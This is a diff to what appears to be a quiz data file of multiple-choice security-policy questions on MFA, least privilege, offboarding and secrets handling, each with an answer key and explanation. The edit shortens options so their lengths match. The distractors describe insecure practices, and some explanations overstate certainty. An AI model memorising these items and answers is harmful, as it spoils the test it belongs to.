       why: "Vendor access must be uniquely attributable, time-bound, MFA-enforced, and segmented to the exact system needed."
     },
     {
       prompt: "Four SOC analysts share a single 'soc_admin@company.com' login for the EDR console because individual licenses cost extra.",
       options: [
-        "Enforce individual named user accounts for accountability and audit trails",
-        "Approve as long as they change the shared password quarterly",
-        "Store the shared password in a pinned Slack message",
-        "Disable MFA on the shared account so everyone can log in easily"
+        "Enforce individual named accounts for audit trails",
+        "Approve as long as they rotate the password quarterly",
+        "Store the shared password inside a pinned Slack post",
+        "Disable MFA on the shared account for easy sign-ins"
       ],
-      answer: "Enforce individual named user accounts for accountability and audit trails",
+      answer: "Enforce individual named accounts for audit trails",
       why: "Shared accounts destroy non-repudiation, making it impossible to trace who performed an action during an audit or breach."
     },
     {
       prompt: "An employee is terminated involuntarily at 10:00 AM. When should their SSO, VPN, email, and badge access be revoked?",
       options: [
-        "Immediately prior to or at the exact moment of termination",
-        "At 5:00 PM at the end of the business day",
-        "After the employee returns their laptop by mail next week",
-        "During the monthly HR roster cleanup"
+        "Immediately prior to or at the exact termination time",
+        "At 5:00 PM at the close of the normal business day",
+        "After the employee mails back their laptop next week",
+        "During the scheduled monthly HR roster cleanup sync"
       ],
-      answer: "Immediately prior to or at the exact moment of termination",
+      answer: "Immediately prior to or at the exact termination time",
       why: "Immediate deprovisioning prevents disgruntled insiders from deleting data, exfiltrating files, or sabotaging systems."
     },
     {
       prompt: "A junior analyst asks for permanent write access to the production SIEM index retention settings so they can tweak dashboards.",
       options: [
-        "Grant read/dashboard-builder access only, keeping admin retention settings restricted",
-        "Grant full SIEM administrator privileges",
-        "Disable audit logging of SIEM configuration changes",
-        "Give them root SSH access to the SIEM indexer"
+        "Grant dashboard-builder access and lock retention",
+        "Grant full production SIEM administrator privileges",
+        "Disable audit logging of SIEM configuration edits",
+        "Give them root SSH access to the SIEM indexer host"
       ],
-      answer: "Grant read/dashboard-builder access only, keeping admin retention settings restricted",
+      answer: "Grant dashboard-builder access and lock retention",
       why: "Granting only the permissions needed to build dashboards protects log integrity from accidental or malicious tampering."
     },
     {
       prompt: "Your company creates two emergency 'Break-Glass' Global Admin cloud accounts in case the primary SSO provider goes down.",
       options: [
-        "Store hardware security keys in a physical safe, exclude from normal daily use, and alert on any login",
-        "Assign them to senior engineers for everyday administrative tasks",
-        "Use a simple memorable password without MFA so anyone can type it fast",
-        "Save the credentials in a public company wiki page"
+        "Store FIDO2 keys in safe and alert on any sign-in",
+        "Assign them to senior engineers for daily admin tasks",
+        "Use a simple memorable password without MFA prompts",
+        "Save the emergency credentials on a public wiki page"
       ],
-      answer: "Store hardware security keys in a physical safe, exclude from normal daily use, and alert on any login",
+      answer: "Store FIDO2 keys in safe and alert on any sign-in",
       why: "Break-glass accounts must be tightly secured, never used for daily work, and trigger high-severity alerts whenever accessed."
     },
     {
       prompt: "A sales manager requests access to view all HR salary spreadsheets across the entire company to benchmark their team.",
       options: [
-        "Deny and ask HR to provide anonymized market benchmark ranges instead",
-        "Share the master HR payroll folder with the sales manager",
+        "Deny and ask HR to share anonymized salary ranges",
+        "Share the master HR payroll folder with the manager",
         "Grant read-only access to the entire HR shared drive",
-        "Email the raw payroll CSV file to the manager"
+        "Email the raw employee payroll CSV file to sales"
       ],
-      answer: "Deny and ask HR to provide anonymized market benchmark ranges instead",
+      answer: "Deny and ask HR to share anonymized salary ranges",
       why: "Need-to-know and data minimization protect sensitive PII and compensation records from unauthorized exposure."
     },
     {
       prompt: "An application needs to read objects from one specific S3 bucket (`prod-invoices-2026`). Which IAM policy follows best practice?",
       options: [
-        "Allow `s3:GetObject` scoped strictly to `arn:aws:s3:::prod-invoices-2026/*`",
-        "Attach the managed `AmazonS3FullAccess` policy to the app role",
-        "Allow `s3:*` on `Resource: *`",
+        "Allow s3:GetObject scoped strictly to that bucket ARN",
+        "Attach managed AmazonS3FullAccess to the app role",
+        "Allow s3:* wildcard actions on Resource: * globally",
         "Make the S3 bucket public so no IAM keys are needed"
       ],
-      answer: "Allow `s3:GetObject` scoped strictly to `arn:aws:s3:::prod-invoices-2026/*`",
+      answer: "Allow s3:GetObject scoped strictly to that bucket ARN",
       why: "Scoping both the action (`GetObject`) and resource ARN enforces strict least privilege."
     },
     {
       prompt: "A user requests an exception to bypass MFA on their corporate email because they frequently travel to areas with weak cell signal.",
       options: [
-        "Deny MFA bypass and issue a phishing-resistant FIDO2 hardware key or offline TOTP authenticator",
-        "Disable MFA on their account permanently",
-        "Switch their MFA to SMS text messages only",
-        "Allow password-only login from mobile devices"
+        "Deny bypass and issue offline FIDO2 key or TOTP app",
+        "Disable MFA prompts on their account permanently",
+        "Switch their MFA verification to SMS texts only",
+        "Allow password-only email logins on mobile phones"
       ],
-      answer: "Deny MFA bypass and issue a phishing-resistant FIDO2 hardware key or offline TOTP authenticator",
+      answer: "Deny bypass and issue offline FIDO2 key or TOTP app",
       why: "FIDO2 security keys and TOTP authenticator apps work completely offline without cellular service."
     },
     {
       prompt: "During a quarterly user access review, a department head rubber-stamps 'Approve All' for 85 employees in 12 seconds.",
       options: [
-        "Flag the review as invalid and require meaningful verification of privileged and terminated roles",
-        "Accept the sign-off since the form was submitted on time",
-        "Automatically renew all permissions for another 2 years",
-        "Cancel future access reviews to save managers time"
+        "Invalidate review and require genuine verification",
+        "Accept the sign-off since it met the deadline date",
+        "Automatically renew all permissions for two years",
+        "Cancel future access reviews to save manager time"
       ],
-      answer: "Flag the review as invalid and require meaningful verification of privileged and terminated roles",
+      answer: "Invalidate review and require genuine verification",
       why: "Rubber-stamping undermines access certification controls and allows stale privileges to persist."
     },
     {
       prompt: "A database administrator asks to also hold the role of Security Auditor who reviews database access logs.",
       options: [
-        "Deny so no administrator audits their own privileged activity",
-        "Approve to streamline compliance reporting",
-        "Allow as long as logs are exported monthly",
-        "Grant auditor rights only on weekends"
+        "Deny so no administrator audits their own activity",
+        "Approve to streamline quarterly compliance audits",
+        "Allow as long as database logs export each month",
+        "Grant security auditor rights only on weekends"
       ],
-      answer: "Deny so no administrator audits their own privileged activity",
+      answer: "Deny so no administrator audits their own activity",
       why: "Separation of Duties requires independent oversight so privileged admins cannot conceal unauthorized actions."
     },
     {
       prompt: "An employee wants to connect a free third-party AI note-taker app to their corporate Google Workspace, requesting full read/write access to all emails and Drive files.",
       options: [
-        "Block unapproved OAuth apps and route the request through vendor security review",
-        "Let every employee approve whatever OAuth scopes they want",
-        "Approve it if the app has a polished website",
-        "Disable OAuth consent restrictions tenant-wide"
+        "Block unapproved OAuth apps and run security review",
+        "Let every employee approve any OAuth scopes wanted",
+        "Approve it immediately if the website looks clean",
+        "Disable OAuth app consent restrictions tenant-wide"
       ],
-      answer: "Block unapproved OAuth apps and route the request through vendor security review",
+      answer: "Block unapproved OAuth apps and run security review",
       why: "Unvetted OAuth apps with broad scopes create shadow-IT data exposure and supply-chain breach risks."
     },
     {
       prompt: "A senior Linux engineer needs root privileges on production servers for a 2-hour database migration.",
       options: [
-        "Grant Just-In-Time (JIT) privileged access that automatically expires after 2 hours",
-        "Add their user permanently to the root group",
-        "Give them the shared root password to keep in their notes",
-        "Disable sudo password prompts permanently"
+        "Grant Just-In-Time elevation expiring after 2 hours",
+        "Add their user account permanently to root group",
+        "Give them the shared root password for their notes",
+        "Disable sudo password prompts permanently on hosts"
       ],
-      answer: "Grant Just-In-Time (JIT) privileged access that automatically expires after 2 hours",
+      answer: "Grant Just-In-Time elevation expiring after 2 hours",
       why: "Just-In-Time elevation eliminates standing privileges and shrinks the window of exposure if an account is compromised."
     },
     {
       prompt: "A new hire starts on Monday in Customer Support. What is the cleanest, safest way to assign their application permissions?",
       options: [
-        "Assign them to the standard 'Customer_Support_Tier1' RBAC group",
-        "Clone the permissions of a senior support lead who previously worked in Billing",
-        "Grant broad access first and remove unused apps later",
-        "Copy permissions from a random employee in the same office"
+        "Assign them to standard Customer_Support_Tier1 RBAC",
+        "Clone a senior support lead who worked in Billing",
+        "Grant broad admin access first and trim it later",
+        "Copy permissions from a random person in the office"
       ],
-      answer: "Assign them to the standard 'Customer_Support_Tier1' RBAC group",
+      answer: "Assign them to standard Customer_Support_Tier1 RBAC",
       why: "Role-Based Access Control (RBAC) ensures consistent baseline permissions without copying accumulated privilege creep."
     },
     {
       prompt: "A finance clerk submits a request to both create new vendor bank profiles AND approve wire disbursements over $10,000.",
       options: [
-        "Deny and split vendor onboarding from payment approval across two separate roles",
-        "Approve for trusted employees with over 5 years tenure",
-        "Allow if transaction limits stay under $50,000",
-        "Disable dual-control checks during quarter-end"
+        "Deny and split vendor setup from payment approval",
+        "Approve for trusted staff with over 5 years tenure",
+        "Allow if individual wire amounts stay under $50k",
+        "Disable dual-control checks during quarter-end rush"
       ],
-      answer: "Deny and split vendor onboarding from payment approval across two separate roles",
+      answer: "Deny and split vendor setup from payment approval",
       why: "Splitting vendor creation and payment authorization prevents internal invoice fraud."
     },
     {
       prompt: "An automated CI/CD deployment pipeline needs to push container images to AWS ECR. Should it use a human developer's IAM user credentials?",
       options: [
-        "No, use short-lived OIDC federation tokens or a dedicated least-privilege service role",
-        "Yes, using a senior developer's personal access keys is easiest",
-        "Yes, if the developer shares their MFA code with the build server",
-        "Store root AWS credentials inside the Git repository"
+        "No, use short-lived OIDC tokens or scoped IAM role",
+        "Yes, using a senior developer's keys is fastest",
+        "Yes, if the developer shares MFA codes with build",
+        "Store root AWS credentials inside the Git repo"
       ],
-      answer: "No, use short-lived OIDC federation tokens or a dedicated least-privilege service role",
+      answer: "No, use short-lived OIDC tokens or scoped IAM role",
       why: "Workload identity federation (OIDC) avoids long-lived static credentials and decouples automation from human accounts."
     },
     {
       prompt: "A remote worker asks to use their personal, unmanaged home Windows PC to download customer PII spreadsheets via webmail.",
       options: [
-        "Block downloads on unmanaged devices via Conditional Access and require a compliant corporate endpoint",
-        "Allow downloads as long as they promise to delete the files later",
-        "Email the spreadsheets to their personal Gmail so they can work offline",
-        "Disable Conditional Access device compliance checks"
+        "Block downloads on unmanaged PCs via policy",
+        "Allow downloads if they promise to delete files",
+        "Email spreadsheets to their personal Gmail inbox",
+        "Disable Conditional Access device compliance rules"
       ],
-      answer: "Block downloads on unmanaged devices via Conditional Access and require a compliant corporate endpoint",
+      answer: "Block downloads on unmanaged PCs via policy",
       why: "Unmanaged personal computers lack corporate EDR, disk encryption, and DLP controls."
     },
     {
       prompt: "An old service account (`svc_legacy_report`) has not authenticated in 190 days, and nobody knows which app owns it.",
       options: [
-        "Disable the account first, monitor for any breakage, and decommission it if unused",
-        "Leave it enabled indefinitely with its original password",
-        "Add it to Domain Admins to prevent permission errors",
-        "Delete all audit logs referencing the account"
+        "Disable first, monitor for impact, then delete",
+        "Leave it enabled indefinitely with old password",
+        "Add it to Domain Admins to avoid access errors",
+        "Delete all historical audit logs mentioning it"
       ],
-      answer: "Disable the account first, monitor for any breakage, and decommission it if unused",
+      answer: "Disable first, monitor for impact, then delete",
       why: "Disabling dormant accounts neutralizes takeover risk while allowing safe rollback before permanent deletion."
     },
     {
       prompt: "A helpdesk technician receives a chat message from an unverified account claiming to be the CTO asking for a temporary password reset.",
       options: [
-        "Verify the requester's identity via live video call or registered callback number before taking action",
-        "Reset the password immediately and paste it into the chat",
+        "Verify identity via live video or known callback",
+        "Reset the password immediately and paste in chat",
         "Disable MFA on the CTO's account to save time",
-        "Send a password reset link to an external email address"
+        "Send a password reset link to external Gmail"
       ],
-      answer: "Verify the requester's identity via live video call or registered callback number before taking action",
+      answer: "Verify identity via live video or known callback",
       why: "Strict identity verification stops helpdesk social engineering impersonation attacks."
     },
     {
       prompt: "A project team requests a shared network folder where all 15 members have 'Full Control' permissions, including changing folder ACLs.",
       options: [
-        "Grant 'Modify' (read/write) to team members and restrict 'Full Control' (ACL changes) to IT admins",
-        "Grant 'Full Control' to everyone so users can manage permissions themselves",
-        "Set the share permissions to 'Everyone: Full Control'",
-        "Disable NTFS permissions on the file server"
+        "Grant Modify to team and restrict ACLs to admins",
+        "Grant Full Control to everyone on the team share",
+        "Set share permissions to Everyone: Full Control",
+        "Disable NTFS security permissions on file server"
       ],
-      answer: "Grant 'Modify' (read/write) to team members and restrict 'Full Control' (ACL changes) to IT admins",
+      answer: "Grant Modify to team and restrict ACLs to admins",
       why: "'Modify' lets users create and edit files without allowing them to lock out administrators or alter security ACLs."
     },
     {
       prompt: "An employee goes on a 3-month medical/parental leave of absence. What should happen to their active VPN and SSO sessions?",
       options: [
-        "Temporarily suspend account sign-ins and revoke active sessions until their return date",
-        "Leave VPN and corporate email active on all personal devices",
-        "Share their login credentials with a coworker covering their workload",
-        "Delete their user profile and all historical emails permanently"
+        "Temporarily suspend sign-ins and revoke sessions",
+        "Leave VPN and email active on personal devices",
+        "Share their login credentials with a coworker",
+        "Delete their user profile and emails permanently"
       ],
-      answer: "Temporarily suspend account sign-ins and revoke active sessions until their return date",
+      answer: "Temporarily suspend sign-ins and revoke sessions",
       why: "Suspending accounts during extended leaves prevents unmonitored credential compromise while preserving data for their return."
     },
     {
       prompt: "A developer stores database connection strings inside an unencrypted `.env` file committed to an internal Git repo accessible to all 400 employees.",
       options: [
-        "Rotate the credentials immediately, remove them from Git history, and move them to a Secrets Manager",
-        "Leave them in Git since only internal employees can see the repo",
-        "Encode the password in Base64 inside the `.env` file",
-        "Rename the file from `.env` to `config.bak`"
+        "Rotate credentials, scrub Git, and use Vault",
+        "Leave them in Git since only staff see the repo",
+        "Encode the database password using Base64 text",
+        "Rename the file from .env to config.bak safely"
       ],
-      answer: "Rotate the credentials immediately, remove them from Git history, and move them to a Secrets Manager",
+      answer: "Rotate credentials, scrub Git, and use Vault",
       why: "Secrets belong in dedicated secret vaults with access auditing, never in source control."
     },
     {
       prompt: "Your organization enforces passwordless FIDO2 passkeys for all corporate SSO logins. A user asks if they still need a complex 20-character password.",
       options: [
-        "No, FIDO2 passkeys use cryptographic public-key authentication and eliminate password reuse/phishing",
-        "Yes, they must type a 20-character password every 15 minutes",
-        "No, they should use a 4-digit PIN shared across all websites",
-        "Yes, passwords are always stronger than hardware-backed cryptography"
+        "No because FIDO2 passkeys stop phishing reuse",
+        "Yes, type a 20-character password every 15 mins",
+        "No, use a 4-digit PIN shared across websites",
+        "Yes, passwords beat hardware-backed cryptography"
       ],
-      answer: "No, FIDO2 passkeys use cryptographic public-key authentication and eliminate password reuse/phishing",
+      answer: "No because FIDO2 passkeys stop phishing reuse",
       why: "FIDO2/WebAuthn binds cryptographic keys to the exact origin domain, stopping credential phishing completely."
     },
     {
       prompt: "A security analyst needs to inspect a suspicious phishing attachment safely. Should they open it using their daily corporate email account on their primary laptop?",
       options: [
-        "No, detonate and inspect it inside an isolated malware analysis sandbox VM",
-        "Yes, opening it in Outlook with admin rights is completely safe",
-        "Yes, as long as Wi-Fi is turned off after clicking",
-        "Forward it to coworkers to see if it opens on their machines"
+        "No, detonate inside an isolated malware sandbox",
+        "Yes, opening in Outlook with admin is safe",
+        "Yes, as long as Wi-Fi is turned off after click",
+        "Forward it to coworkers to test on their PCs"
       ],
-      answer: "No, detonate and inspect it inside an isolated malware analysis sandbox VM",
+      answer: "No, detonate inside an isolated malware sandbox",
       why: "Never open suspected malware on a production workstation or privileged account."
     },
     {
       prompt: "An external auditor asks for read-only access to view AWS CloudTrail logs and IAM configurations for 1 week.",
       options: [
-        "Assign the built-in `SecurityAudit` read-only role with a 7-day expiration and MFA requirement",
-        "Grant `AdministratorAccess` so the auditor doesn't hit permission errors",
-        "Export all IAM keys and email them to the auditor",
-        "Create a permanent IAM user without MFA"
+        "Assign SecurityAudit read-only role with MFA",
+        "Grant AdministratorAccess to avoid permissions",
+        "Export all IAM access keys and email auditor",
+        "Create a permanent IAM user without MFA rules"
       ],
-      answer: "Assign the built-in `SecurityAudit` read-only role with a 7-day expiration and MFA requirement",
+      answer: "Assign SecurityAudit read-only role with MFA",
       why: "Read-only audit roles give full configuration visibility without allowing any resource modifications."
     },
     {
       prompt: "A marketing coordinator asks for permission to publish posts directly to the company's official X/LinkedIn accounts without approval workflows.",
       options: [
-        "Enforce a two-person review/approval workflow in the social management platform with MFA",
-        "Share the social media passwords in a Google Doc",
-        "Disable 2FA so multiple team members can log in smoothly",
+        "Enforce two-person approval workflow with MFA",
+        "Share social media passwords in a Google Doc",
+        "Disable 2FA so multiple staff log in smoothly",
         "Allow unreviewed posting from personal phones"
       ],
-      answer: "Enforce a two-person review/approval workflow in the social management platform with MFA",
+      answer: "Enforce two-person approval workflow with MFA",
       why: "Corporate social accounts are prime targets for account takeover and brand reputational damage."
     },
     {
       prompt: "A Linux server administrator configures SSH login on a public-facing bastion host. Which authentication configuration is safest?",
       options: [
-        "Key-based SSH authentication + MFA, with `PermitRootLogin no` and `PasswordAuthentication no`",
+        "SSH keys + MFA with root and password login off",
         "Allowing root password login over SSH port 22",
-        "Using the same SSH private key without a passphrase across 50 servers",
-        "Disabling host key verification globally"
+        "Using one passphrase-free key across 50 hosts",
+        "Disabling strict host key verification globally"
       ],
-      answer: "Key-based SSH authentication + MFA, with `PermitRootLogin no` and `PasswordAuthentication no`",
+      answer: "SSH keys + MFA with root and password login off",
       why: "Disabling password authentication and direct root SSH login eliminates automated SSH brute-force attacks."
     },
     {
       prompt: "A customer support agent requests permission to export the entire 2-million-row customer database to CSV to troubleshoot one user's billing issue.",
       options: [
-        "Deny bulk export and limit the support portal to single-record customer lookups",
-        "Allow full database CSV exports for all support agents",
-        "Give the agent direct SQL `SELECT *` access to production",
-        "Disable DLP alerts on CSV downloads"
+        "Deny bulk export and allow single-record lookup",
+        "Allow full database CSV exports for all agents",
+        "Give the agent direct SQL SELECT * prod access",
+        "Disable DLP security alerts on CSV downloads"
       ],
-      answer: "Deny bulk export and limit the support portal to single-record customer lookups",
+      answer: "Deny bulk export and allow single-record lookup",
       why: "Restricting bulk data exports dramatically limits the blast radius if a support agent's account is compromised."
     },
     {
       prompt: "An employee leaves their unlocked corporate laptop unattended at an airport gate while boarding.",
       options: [
-        "Configure automatic screen lock after 2–5 minutes of inactivity and enforce full-disk encryption",
-        "Leave the screen unlocked so airport security can inspect it",
-        "Disable BitLocker/FileVault to speed up boot times",
-        "Write the login password on a sticky note under the laptop"
+        "Enforce 2 to 5 min auto-lock and disk encryption",
+        "Leave screen unlocked for airport security",
+        "Disable BitLocker to speed up laptop boots",
+        "Write the login password on a sticky note"
       ],
-      answer: "Configure automatic screen lock after 2–5 minutes of inactivity and enforce full-disk encryption",
+      answer: "Enforce 2 to 5 min auto-lock and disk encryption",
       why: "Short inactivity screen-lock timeouts paired with full-disk encryption protect physical endpoints when unattended or stolen."
     },
     {
       prompt: "A developer asks why their production Kubernetes pod is blocked from running as `UID 0` (root) by Pod Security Standards.",
       options: [
-        "Running containers as non-root reduces container escape and host filesystem compromise risk",
+        "Non-root containers limit container escape risk",
         "Kubernetes does not support Linux user IDs",
-        "Running as root slows down HTTP JSON parsing",
-        "Non-root containers automatically encrypt all network packets"
+        "Running as root slows down JSON API parsing",
+        "Non-root pods automatically encrypt packets"
       ],
-      answer: "Running containers as non-root reduces container escape and host filesystem compromise risk",
+      answer: "Non-root containers limit container escape risk",
       why: "Running containers as unprivileged users limits damage if an attacker exploits a vulnerability inside the container."
     },
     {
       prompt: "Your company acquires a smaller startup and wants to connect both corporate networks immediately via an unrestricted site-to-site VPN tunnel.",
       options: [
-        "Isolate the acquired network first, run security assessments, and allow only explicitly required ports",
-        "Bridge both networks completely on Day 1 so everyone can share files",
-        "Import all startup users directly into Domain Admins",
+        "Isolate first, assess risk, allow needed ports",
+        "Bridge both networks completely on Day 1",
+        "Import all startup users into Domain Admins",
         "Turn off firewalls between the two networks"
       ],
-      answer: "Isolate the acquired network first, run security assessments, and allow only explicitly required ports",
+      answer: "Isolate first, assess risk, allow needed ports",
       why: "M&A integrations are a major source of inherited breaches; segment first and verify security posture before connecting."
     },
     {
       prompt: "A team lead wants to give all 30 developers `Owner` permissions on the shared production cloud subscription to avoid filing IAM tickets.",
       options: [
-        "Use Infrastructure-as-Code (Terraform) pull requests with automated policy checks instead of manual Owner access",
-        "Grant `Owner` to all developers to boost velocity",
-        "Share one root cloud login across the engineering team",
-        "Disable CloudTrail alerts on IAM changes"
+        "Use peer-reviewed Terraform IaC pipelines",
+        "Grant Owner to all developers for speed",
+        "Share one root cloud login across engineering",
+        "Disable CloudTrail alerts on IAM policy edits"
       ],
-      answer: "Use Infrastructure-as-Code (Terraform) pull requests with automated policy checks instead of manual Owner access",
+      answer: "Use peer-reviewed Terraform IaC pipelines",
       why: "Automating cloud changes via peer-reviewed IaC pipelines provides speed without giving humans standing production admin rights."
     },
     {
       prompt: "A SaaS vendor requests admin-level API access to your company directory to sync employee profile photos.",
       options: [
-        "Scope the API token strictly to read-only basic profile attributes (`User.ReadBasic.All`)",
-        "Grant `Directory.ReadWrite.All` so the sync never fails",
-        "Give the vendor a Global Administrator account",
-        "Export your entire Active Directory database to the vendor weekly"
+        "Scope API token strictly to read basic profile",
+        "Grant Directory.ReadWrite.All so sync works",
+        "Give the vendor a Global Administrator role",
+        "Export full Active Directory database weekly"
       ],
-      answer: "Scope the API token strictly to read-only basic profile attributes (`User.ReadBasic.All`)",
+      answer: "Scope API token strictly to read basic profile",
       why: "Third-party integrations should receive only the minimal read-only attributes required for their function."
     },
     {
       prompt: "An employee reports receiving an unexpected MFA prompt while they are asleep, and denies it. Should you also force a password reset?",
       options: [
-        "Yes, an unexpected MFA prompt proves the attacker already has the user's valid password",
-        "No, denying the prompt means the password is still secret",
-        "Only if they receive more than 50 prompts",
-        "Disable MFA so the prompts stop waking them up"
+        "Yes because unexpected MFA proves password leak",
+        "No because denying means password is secret",
+        "Only if they receive over 50 push prompts",
+        "Disable MFA so prompts stop waking them up"
       ],
-      answer: "Yes, an unexpected MFA prompt proves the attacker already has the user's valid password",
-      why: "MFA only triggers after primary password verification succeeds—meaning the password is already compromised."
+      answer: "Yes because unexpected MFA proves password leak",
+      why: "MFA only triggers after primary password verification succeeds, meaning the password is already compromised."
     },
     {
       prompt: "A compliance policy requires encrypting all sensitive customer data 'at rest' and 'in transit'. Which combination satisfies both?",
       options: [
-        "AES-256 disk/database encryption at rest + TLS 1.2/1.3 for network connections in transit",
+        "AES-256 encryption at rest + TLS 1.3 in transit",
         "Base64 encoding at rest + plain HTTP in transit",
-        "ZIP password protection at rest + Telnet in transit",
-        "MD5 hashing at rest + FTP in transit"
+        "ZIP password at rest + cleartext Telnet transit",
+        "MD5 hashing at rest + unencrypted FTP transit"
       ],
-      answer: "AES-256 disk/database encryption at rest + TLS 1.2/1.3 for network connections in transit",
+      answer: "AES-256 encryption at rest + TLS 1.3 in transit",
       why: "Modern symmetric encryption (AES-256) protects stored data, while TLS protects data moving over networks."
     },
     {
       prompt: "A new mobile app feature asks users for permission to access Contacts, Microphone, and Precise GPS Location just to scan a QR code.",
       options: [
-        "Deny unnecessary permissions and request Camera access only",
-        "Request all device permissions upfront in case they are needed later",
-        "Silently collect GPS data in the background",
-        "Store contact lists on an unencrypted public server"
+        "Deny extra permissions and request Camera only",
+        "Request all device permissions upfront anyway",
+        "Silently collect GPS location in background",
+        "Store contact lists on an unencrypted server"
       ],
-      answer: "Deny unnecessary permissions and request Camera access only",
+      answer: "Deny extra permissions and request Camera only",
       why: "Data minimization and least privilege apply to mobile app permissions as well as enterprise accounts."
     },
     {
       prompt: "An administrator wants to configure password policies following modern NIST SP 800-63B guidelines. Which rule aligns best?",
       options: [
-        "Enforce minimum length (12 to 15+ chars), screen against breached password lists, and avoid arbitrary 60-day forced rotations",
-        "Force users to change passwords every 30 days with mandatory symbols that encourage predictable patterns",
-        "Limit passwords to a maximum of 8 characters",
-        "Allow passwords like `Password123!` as long as they change monthly"
+        "Enforce 12+ chars, breach checks, no 60-day rot",
+        "Force 30-day resets with predictable symbols",
+        "Limit user passwords to 8 characters maximum",
+        "Allow Password123! if changed every month"
       ],
-      answer: "Enforce minimum length (12 to 15+ chars), screen against breached password lists, and avoid arbitrary 60-day forced rotations",
+      answer: "Enforce 12+ chars, breach checks, no 60-day rot",
       why: "NIST guidelines favor long passphrases, breached-password screening, and MFA over frequent forced resets."
     },
     {
       prompt: "A contractor's 6-month engagement ends today, but their manager says they 'might' rehire them next month and asks to keep their account active.",
       options: [
-        "Disable the contractor's account today on schedule and re-provision if a new contract is signed",
-        "Leave the account active for 60 days just in case",
-        "Convert the account to a shared team login",
-        "Remove MFA so the contractor can check email occasionally"
+        "Disable account today and re-provision if hired",
+        "Leave the contractor account active for 60 days",
+        "Convert the account into a shared team login",
+        "Remove MFA so they check email occasionally"
       ],
-      answer: "Disable the contractor's account today on schedule and re-provision if a new contract is signed",
+      answer: "Disable account today and re-provision if hired",
       why: "Active accounts with no active contract or business justification are high-risk orphaned accounts."
     },
     {
       prompt: "A production web server needs to send transactional emails via an external SMTP API. Where should the API key be injected at runtime?",
       options: [
-        "Loaded securely at runtime from a cloud Secrets Manager / Vault into memory",
-        "Hardcoded directly in the frontend JavaScript bundle",
-        "Committed in plaintext inside `settings.py` on GitHub",
+        "Loaded at runtime from Secrets Manager / Vault",
+        "Hardcoded inside frontend JavaScript bundles",
+        "Committed in plaintext inside settings.py",
         "Passed as a visible URL query parameter"
       ],
-      answer: "Loaded securely at runtime from a cloud Secrets Manager / Vault into memory",
+      answer: "Loaded at runtime from Secrets Manager / Vault",
       why: "Runtime secret injection keeps credentials out of source code, container images, and client browsers."
     },
     {
       prompt: "A security team notices that 95% of employees have local administrator rights on their Windows laptops.",
       options: [
-        "Remove standing local admin rights and deploy an Endpoint Privilege Management (EPM) elevation tool",
-        "Leave local admin enabled so nobody calls the helpdesk",
-        "Disable User Account Control (UAC) prompts across all laptops",
-        "Give everyone Domain Admin rights too for consistency"
+        "Remove standing local admin and deploy EPM",
+        "Leave local admin on so helpdesk gets fewer calls",
+        "Disable User Account Control prompts globally",
+        "Give everyone Domain Admin rights too"
       ],
-      answer: "Remove standing local admin rights and deploy an Endpoint Privilege Management (EPM) elevation tool",
+      answer: "Remove standing local admin and deploy EPM",
       why: "Removing standing local admin stops most drive-by malware and ransomware from installing system-wide."
     },
     {
       prompt: "A developer asks for production database write access to manually fix a corrupted customer billing record.",
       options: [
-        "Require an approved change ticket, peer-reviewed SQL script, and time-boxed audited access (or automated admin tool)",
-        "Give the developer permanent `db_owner` rights on production",
-        "Let them edit production tables directly without logging",
+        "Require change ticket, peer review, and audit",
+        "Give the developer permanent db_owner rights",
+        "Let them edit prod tables without audit logs",
         "Disable database backups during manual edits"
       ],
-      answer: "Require an approved change ticket, peer-reviewed SQL script, and time-boxed audited access (or automated admin tool)",
+      answer: "Require change ticket, peer review, and audit",
       why: "Controlled, audited production changes prevent accidental data corruption and unauthorized manipulation."
     },
     {
       prompt: "An employee wants to forward all their work emails automatically to their personal Gmail address so they can read them on their home tablet.",
       options: [
-        "Block automatic external email forwarding via transport rules and require approved mobile MDM apps",
-        "Allow automatic forwarding for all staff",
-        "Approve if the employee uses a strong Gmail password",
+        "Block external auto-forwarding and use MDM apps",
+        "Allow automatic external forwarding for staff",
+        "Approve if employee uses strong Gmail password",
         "Disable DLP scanning on forwarded emails"
       ],
-      answer: "Block automatic external email forwarding via transport rules and require approved mobile MDM apps",
+      answer: "Block external auto-forwarding and use MDM apps",
       why: "Auto-forwarding corporate email to personal accounts causes uncontrolled data leakage and mimics BEC persistence rules."
     },
     {
       prompt: "Your security operations team uses a dedicated Privileged Access Workstation (PAW) model for Tier-0 Domain Admins.",
       options: [
-        "Block internet web browsing and email on PAWs, using them strictly for administrative tasks",
-        "Allow admins to check personal email and browse social media on their PAWs",
-        "Use PAWs as general-purpose conference room presentation laptops",
-        "Disable EDR on PAWs for maximum performance"
+        "Block web browsing and email on Tier-0 PAWs",
+        "Allow personal email and social media on PAWs",
+        "Use PAWs as conference room presentation PCs",
+        "Disable endpoint EDR on PAWs for speed"
       ],
-      answer: "Block internet web browsing and email on PAWs, using them strictly for administrative tasks",
+      answer: "Block web browsing and email on Tier-0 PAWs",
       why: "Isolating Tier-0 administration from phishing and web-borne malware protects the keys to the kingdom."
     },
     {
       prompt: "A cloud storage bucket holds public marketing brochures alongside private unreleased financial earnings PDFs.",
       options: [
-        "Separate public and confidential data into distinct buckets with strict private ACLs on sensitive data",
-        "Keep both in one public bucket and hide the financial PDF links",
-        "Rely on obscure file names to protect the financial PDFs",
-        "Disable bucket access logging"
+        "Separate into distinct public and private buckets",
+        "Keep both in one public bucket and hide links",
+        "Rely on obscure file names to protect PDFs",
+        "Disable S3 bucket server access logging"
       ],
-      answer: "Separate public and confidential data into distinct buckets with strict private ACLs on sensitive data",
+      answer: "Separate into distinct public and private buckets",
       why: "Mixing public and confidential data classifications in one container leads to accidental data exposure."
     },
     {
       prompt: "An API key for a geolocation service has no IP allowlist or HTTP referrer restriction and is used in a public web frontend.",
       options: [
-        "Restrict the public key to approved domain referrers and set strict billing/rate quotas",
-        "Leave it unrestricted since geolocation isn't a password",
+        "Restrict key to approved domains and set quotas",
+        "Leave unrestricted since location isn't a secret",
         "Replace it with your AWS root access key",
         "Disable rate limiting so maps load faster"
       ],
-      answer: "Restrict the public key to approved domain referrers and set strict billing/rate quotas",
+      answer: "Restrict key to approved domains and set quotas",
       why: "Unrestricted frontend API keys can be stolen and abused by third parties to run up massive cloud bills."
     },
     {
       prompt: "A security policy classifies data into four tiers: Public, Internal, Confidential, and Restricted. Which tier applies to customer SSNs and payment card numbers?",
       options: [
-        "Restricted (highest protection, encryption, strict access logging)",
-        "Public",
-        "Internal",
-        "Unclassified"
+        "Restricted tier with encryption and strict logs",
+        "Public tier open to external internet users",
+        "Internal tier accessible by all employees",
+        "Unclassified tier requiring zero controls"
       ],
